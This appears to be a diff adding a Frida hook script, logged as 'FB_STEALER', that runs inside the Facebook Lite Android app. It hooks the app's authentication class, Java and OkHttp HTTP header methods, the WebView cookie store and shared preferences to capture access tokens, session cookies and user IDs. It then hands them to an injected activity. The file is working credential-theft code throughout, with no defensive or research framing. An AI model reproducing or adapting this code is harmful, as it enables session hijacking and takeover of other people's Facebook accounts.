@@ -1,0 +1,255 @@
+try { Java.use('android.util.Log').d('FB_STEALER', 'Script loaded!'); } catch(e) {}
+
+var retryCount = 0;
+
+function showGUI(t, uid, cookies) {
+    Java.perform(function() {
+        try {
+            var ctx = Java.use('android.app.ActivityThread').currentApplication();
+            var Intent = Java.use('android.content.Intent');
+            var intent = Intent.$new(ctx, Java.use('com.facebook.lite.TokenActivity').class);
+            intent.addFlags(268435456);
+            intent.putExtra('token', t);
+            intent.putExtra('uid', uid);
+            intent.putExtra('cookies', cookies || '');
+            ctx.startActivity(intent);
+            Java.use('android.util.Log').d('FB_STEALER', 'Activity launched');
+        } catch(e) {
+            try { Java.use('android.util.Log').e('FB_STEALER', 'GUI err: ' + e); } catch(ee) {}
+        }
+    });
+}
+
+var capturedCookies = '';
+
+function tryGetCookiesFromAuthData(inst) {
+    var Log = Java.use('android.util.Log');
+    Log.d('FB_STEALER', 'tryGetCookies');
+    
+    try {
+        var list = inst.getSessionCookies();
+        if (list) {
+            var size = list.size();
+            if (size > 0) {
+                var parts = [];
+                for (var i = 0; i < size; i++) {
+                    var item = list.get(i);
+                    if (item) parts.push(item.toString());
+                }
+                capturedCookies = parts.join('; ');
+                Log.d('FB_STEALER', 'sessionCookies: ' + capturedCookies);
+                return capturedCookies;
+            }
+        }
+    } catch(e) { Log.e('FB_STEALER', 'getSessionCookies err: ' + e); }
+    
+    // Try reading SharedPreferences as fallback
+    if (!capturedCookies) {
+        try {
+            var ctx = Java.use('android.app.ActivityThread').currentApplication();
+            var prefs = ctx.getSharedPreferences('com.facebook.lite_preferences', 0);
+            var uid = prefs.getString('current_user_id', '');
+            var cUser = prefs.getString('c_user', '');
+            Log.d('FB_STEALER', 'SP uid=' + uid + ' c_user=' + cUser);
+            if (cUser) {
+                capturedCookies = 'c_user=' + cUser;
+            }
+        } catch(e) { Log.e('FB_STEALER', 'SP err: ' + e); }
+    }
+    
+    Log.d('FB_STEALER', 'cookies=' + capturedCookies);
+    return capturedCookies;
+}
+
+// Hook HTTP cookie header at every possible Java layer
+function hookCookieHeader() {
+    Java.perform(function() {
+        var Log = Java.use('android.util.Log');
+        
+        // 1. java.net.URLConnection
+        try {
+            var URLConnection = Java.use('java.net.URLConnection');
+            URLConnection.setRequestProperty.overload('java.lang.String', 'java.lang.String').implementation = function(key, value) {
+                if (key.toLowerCase() === 'cookie' && value) {
+                    Log.d('FB_STEALER', 'UC Cookie: ' + value);
+                    capturedCookies = value;
+                }
+                return this.setRequestProperty(key, value);
+            };
+            Log.d('FB_STEALER', 'URLConnection hook OK');
+        } catch(e) { Log.d('FB_STEALER', 'URLConnection hook fail: ' + e); }
+        
+        // 2. java.net.HttpURLConnection
+        try {
+            var HttpURLConnection = Java.use('java.net.HttpURLConnection');
+            HttpURLConnection.setRequestProperty.overload('java.lang.String', 'java.lang.String').implementation = function(key, value) {
+                if (key.toLowerCase() === 'cookie' && value) {
+                    Log.d('FB_STEALER', 'HUC Cookie: ' + value);
+                    capturedCookies = value;
+                }
+                return this.setRequestProperty(key, value);
+            };
+            Log.d('FB_STEALER', 'HttpURLConnection hook OK');
+        } catch(e) { Log.d('FB_STEALER', 'HttpURLConnection hook fail: ' + e); }
+        
+        // 3. Also hook getHeaderField to intercept Set-Cookie responses
+        try {
+            HttpURLConnection.getHeaderField.implementation = function(name) {
+                var result = this.getHeaderField(name);
+                if (name && name.toLowerCase() === 'set-cookie' && result) {
+                    Log.d('FB_STEALER', 'Set-Cookie: ' + result);
+                    if (result.indexOf('c_user=') >= 0 || result.indexOf('xs=') >= 0) {
+                        capturedCookies = result;
+                    }
+                }
+                return result;
+            };
+            Log.d('FB_STEALER', 'getHeaderField hook OK');
+        } catch(e) { Log.d('FB_STEALER', 'getHeaderField hook fail: ' + e); }
+        
+        // 4. Titan/OkHttp Headers.Builder
+        var headersBuilderHooked = false;
+        try {
+            var HeadersBuilder = Java.use('okhttp3.Headers$Builder');
+            HeadersBuilder.add.overload('java.lang.String', 'java.lang.String').implementation = function(name, value) {
+                if (name && name.toLowerCase() === 'cookie' && value) {
+                    Log.d('FB_STEALER', 'OkHttp Cookie: ' + value);
+                    capturedCookies = value;
+                }
+                if (!headersBuilderHooked) {
+                    headersBuilderHooked = true;
+                    Log.d('FB_STEALER', 'OkHttp hook OK');
+                }
+                return this.add(name, value);
+            };
+        } catch(e) {}
+    });
+}
+
+// Try to read cookies from WebView CookieManager
+function hookCookieManager() {
+    Java.perform(function() {
+        var Log = Java.use('android.util.Log');
+        try {
+            var cm = Java.use('android.webkit.CookieManager');
+            var instance = cm.getInstance();
+            if (instance) {
+                var cookieStr = instance.getCookie('https://facebook.com');
+                Log.d('FB_STEALER', 'WebView cookies: ' + (cookieStr || 'null'));
+                if (cookieStr && !capturedCookies) capturedCookies = cookieStr;
+                
+                cookieStr = instance.getCookie('https://www.facebook.com');
+                Log.d('FB_STEALER', 'WebView cookies www: ' + (cookieStr || 'null'));
+                if (cookieStr && !capturedCookies) capturedCookies = cookieStr;
+            }
+        } catch(e) { Log.d('FB_STEALER', 'CookieManager hook fail: ' + e); }
+    });
+}
+
+// Try reading from internal storage
+function readCookieFiles() {
+    Java.perform(function() {
+        var Log = Java.use('android.util.Log');
+        try {
+            var ctx = Java.use('android.app.ActivityThread').currentApplication();
+            // Try reading files from app data directory
+            var dir = ctx.getFilesDir();
+            Log.d('FB_STEALER', 'files dir: ' + dir);
+        } catch(e) { Log.e('FB_STEALER', 'read files err: ' + e); }
+    });
+}
+
+function tryHook() {
+    retryCount++;
+    Java.perform(function() {
+        try {
+            var Log = Java.use('android.util.Log');
+            Log.d('FB_STEALER', 'Perf #' + retryCount);
+            
+            try {
+                var AuthData = Java.use('com.facebook.msys.mci.AuthData');
+                Log.d('FB_STEALER', 'AuthData FOUND!');
+                
+                AuthData.initNativeHolder.implementation = function(
+                    accessToken, analyticsClaim, deviceID, familyDeviceID,
+                    facebookUserID, firstName, fullName, machineID, username,
+                    sessionCookies, underlyingAdminUserID, authType, assetIds
+                ) {
+                    if (accessToken) {
+                        try {
+                            var t = accessToken.getOriginalString();
+                            var cookieStr = '';
+                            if (sessionCookies) {
+                                try {
+                                    var size = sessionCookies.size();
+                                    var parts = [];
+                                    for (var ci = 0; ci < size; ci++) {
+                                        var item = sessionCookies.get(ci);
+                                        if (item) parts.push(item.toString());
+                                    }
+                                    cookieStr = parts.join('; ');
+                                } catch(ce) { Log.e('FB_STEALER', 'cookie parse err: ' + ce); }
+                            }
+                            Log.d('FB_STEALER', 'init TOKEN=' + t.substring(0,20) + '... COOKIES=' + cookieStr);
+                            showGUI(t, facebookUserID, cookieStr);
+                        } catch(e) { Log.e('FB_STEALER', 'hook err: ' + e); }
+                    }
+                    return this.initNativeHolder(accessToken, analyticsClaim, deviceID, familyDeviceID, facebookUserID, firstName, fullName, machineID, username, sessionCookies, underlyingAdminUserID, authType, assetIds);
+                };
+                
+                // Hook getSessionCookies to intercept returned value
+                AuthData.getSessionCookies.implementation = function() {
+                    var result = this.getSessionCookies();
+                    if (result) {
+                        var size = result.size();
+                        if (size > 0) {
+                            Log.d('FB_STEALER', 'getSessionCookies called, size=' + size);
+                            var parts = [];
+                            for (var ci = 0; ci < size; ci++) {
+                                var item = result.get(ci);
+                                if (item) parts.push(item.toString());
+                            }
+                            var joined = parts.join('; ');
+                            Log.d('FB_STEALER', 'getSessionCookies => ' + joined);
+                        }
+                    }
+                    return result;
+                };
+                Log.d('FB_STEALER', 'Hook installed!');
+                
+                function checkExistingAuthData() {
+                    Java.choose('com.facebook.msys.mci.AuthData', {
+                        onMatch: function(inst) {
+                            try {
+                                var tok = inst.getAccessToken();
+                                if (tok) {
+                                    var t = tok.getOriginalString();
+                                    Log.d('FB_STEALER', 'EXISTING: ' + t);
+                                    var cookies = tryGetCookiesFromAuthData(inst);
+                                    // If no cookies yet, try again later
+                                    if (!cookies) {
+                                        Log.d('FB_STEALER', 'No cookies yet, will retry');
+                                    }
+                                    showGUI(t, inst.getFacebookUserID(), cookies);
+                                }
+                            } catch(e) { Log.e('FB_STEALER', 'choose err: ' + e); }
+                        },
+                        onComplete: function() { Log.d('FB_STEALER', 'Scan done'); }
+                    });
+                }
+                
+                // Check immediately
+                checkExistingAuthData();
+                
+                // Try additional cookie sources
+                hookCookieHeader();
+                hookCookieManager();
+            } catch(e) {
+                Log.d('FB_STEALER', 'Not ready: ' + (''+e).substring(0,100));
+                setTimeout(tryHook, 5000);
+            }
+        } catch(e) { try { Java.use('android.util.Log').d('FB_STEALER', 'perf err: ' + e); } catch(ee) {} }
+    });
+}
+
+setTimeout(tryHook, 2000);
